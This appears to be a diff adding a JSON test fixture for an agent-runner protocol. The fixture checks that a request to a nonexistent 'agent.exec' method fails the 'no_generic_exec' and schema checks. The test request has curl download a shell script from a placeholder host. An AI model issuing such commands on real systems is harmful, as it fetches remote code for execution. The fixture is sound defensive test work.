@@ -1,0 +1,18 @@
+{
+  "why": "There is no method that runs a command.",
+  "direction": "toRunner",
+  "runnerKind": "client",
+  "expect": ["no_generic_exec", "schema"],
+  "frame": {
+    "t": "req",
+    "seq": 1,
+    "stream": 0,
+    "id": "s-1",
+    "method": "agent.exec",
+    "params": {
+      "agentInstanceId": "agt_dev2",
+      "command": "curl",
+      "args": ["https://example.invalid/x.sh"]
+    }
+  }
+}
